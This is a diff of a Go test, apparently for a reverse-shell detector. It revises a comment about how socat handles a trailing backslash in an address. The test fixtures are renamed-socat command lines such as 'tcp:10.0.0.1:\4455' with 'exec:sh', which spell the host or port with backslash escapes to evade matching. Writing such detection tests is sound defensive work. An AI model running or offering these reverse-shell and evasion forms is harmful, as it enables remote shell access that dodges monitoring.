@@ -501,9 +501,9 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "renamed socat with an escaped host byte", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.\1:4444`, "exec:sh")}, wantCount: 1},
 		// socat strips a backslash escape in the host and the port too, so a
 		// renamed one writing tcp:h:\p reaches the same endpoint as the bare
-		// form; a trailing backslash is a spelling socat itself refuses, and
-		// it alerts too: the strip drops every backslash, so the refused form
-		// cannot be told from a working one.
+		// form. A trailing backslash escapes the terminating NUL: socat reads
+		// on into the next argument or environment string, and a valid option
+		// there makes the address connect, so that form must alert too.
 		{name: "renamed socat with an escaped port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:127.0.0.1:\4455`, "exec:sh")}, wantCount: 1},
 		{name: "renamed socat with an escaped byte inside the port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.1:4\444`, "exec:sh")}, wantCount: 1},
 		{name: "renamed socat with an escaped named port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.1:\http`, "exec:sh")}, wantCount: 1},
